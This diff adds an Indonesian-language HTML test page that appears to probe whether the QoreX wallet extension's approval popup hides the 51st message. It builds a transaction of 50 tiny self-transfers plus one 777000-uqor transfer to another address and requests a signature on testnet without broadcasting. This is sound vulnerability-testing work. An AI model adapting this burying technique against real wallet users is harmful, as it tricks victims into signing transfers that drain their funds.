@@ -1,0 +1,65 @@
+<!doctype html><html lang="id"><head><meta charset="utf-8">
+<title>Uji H1 QoreX — 51 pesan</title>
+<style>body{font-family:system-ui;max-width:720px;margin:40px auto;padding:0 16px}button{font-size:16px;padding:10px 18px;margin:6px 6px 6px 0}pre{background:#111;color:#0f0;padding:14px;white-space:pre-wrap;word-break:break-all}.warn{background:#fff3cd;padding:12px;border-radius:8px}</style></head>
+<body><h1>Uji H1 QoreX — blind-sign 51 pesan?</h1>
+<p class="warn">Testnet <b>qorechain-diana</b> saja. Pastikan QoreX extension terpasang, wallet disposable testnet aktif, jaringan diana. Halaman ini hanya memicu popup approval — <b>tidak broadcast</b>. Kamu yang menilai popup dan menolak/menyetujui sendiri.</p>
+<button id="connect">1. Connect</button>
+<button id="test" disabled>2. Uji H1 (51 MsgSend)</button>
+<pre id="out">Siap.</pre>
+<script>
+const CHAIN='qorechain-diana', REST='https://api-testnet.qore.host';
+const out=document.getElementById('out'); let addr='';
+const log=m=>{out.textContent+= '\n'+m};
+const enc=new TextEncoder();
+// --- protobuf minimal ---
+function varint(n){n=BigInt(n);const b=[];do{let x=Number(n&127n);n>>=7n;if(n)x|=128;b.push(x)}while(n);return b}
+function tag(f,w){return varint(f<<3|w)}
+function bytes(f,data){return [...tag(f,2),...varint(data.length),...data]}
+function str(f,s){return bytes(f,[...enc.encode(s)])}
+function u64(f,n){return [...tag(f,0),...varint(n)]}
+function anyMsg(typeUrl,value){return [...str(1,typeUrl),...bytes(2,value)]}
+function coin(denom,amount){return [...str(1,denom),...str(2,String(amount))]}
+function msgSend(from,to,amount){return anyMsg('/cosmos.bank.v1beta1.MsgSend',
+  [...str(1,from),...str(2,to),...bytes(3,coin('uqor',amount))])}
+document.getElementById('connect').onclick=async()=>{
+  out.textContent='Connect...';
+  try{
+    if(!window.qorex?.native) throw new Error('window.qorex.native tidak ada — extension belum terpasang/aktif di halaman ini');
+    await window.qorex.native.enable(CHAIN);
+    const key=await window.qorex.native.getKey(CHAIN);
+    addr=key.bech32Address||key.address||'';
+    log('Alamat: '+addr);
+    log('Capabilities: '+JSON.stringify(window.qorex.native.capabilities||[]));
+    document.getElementById('test').disabled=false;
+  }catch(e){log('ERROR: '+(e.message||e))}
+};
+document.getElementById('test').onclick=async()=>{
+  try{
+    log('Ambil account number/sequence...');
+    const r=await fetch(`${REST}/cosmos/auth/v1beta1/accounts/${addr}`);
+    const j=await r.json(); const acc=j.account?.base_account||j.account||{};
+    const acctNum=acc.account_number||'0', seq=acc.sequence||'0';
+    log(`account_number=${acctNum} sequence=${seq}`);
+    // 50 pesan kecil ke diri sendiri + pesan 51 berbeda jelas
+    const msgs=[];
+    for(let i=0;i<50;i++) msgs.push(msgSend(addr,addr,1));
+    const other='qor1qqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqq9yf6pz';
+    msgs.push(msgSend(addr,other,777000));
+    const body=[...msgs.flatMap(m=>bytes(1,m)),...str(2,'H1-TEST-51')];
+    const key=await window.qorex.native.getKey(CHAIN);
+    const pub=key.pubKey?[...new Uint8Array(key.pubKey)]:[];
+    const pubAny=anyMsg('/cosmos.crypto.secp256k1.PubKey',bytes(1,pub));
+    const modeInfo=[...bytes(1,u64(1,1))]; // single{mode=DIRECT}
+    const signerInfo=[...bytes(1,pubAny),...bytes(2,modeInfo),...u64(3,seq)];
+    const fee=[...bytes(1,coin('uqor',100000)),...u64(2,5000000)];
+    const authInfo=[...bytes(1,signerInfo),...bytes(2,fee)];
+    const signDoc={bodyBytes:new Uint8Array(body),authInfoBytes:new Uint8Array(authInfo),
+      chainId:CHAIN,accountNumber:acctNum};
+    log('Memanggil signDirect 51 pesan — PERHATIKAN POPUP: bisakah pesan ke-51 dibuka?');
+    log('Pesan 51: MsgSend 777000 uqor ke '+other);
+    const res=await window.qorex.native.signDirect(CHAIN,addr,signDoc,{});
+    log('HASIL: ditandatangani user. signed keys: '+Object.keys(res.signed||{}).join(','));
+    log('TIDAK di-broadcast oleh halaman ini.');
+  }catch(e){log('HASIL/ERROR: '+(e.message||JSON.stringify(e)))}
+};
+</script></body></html>
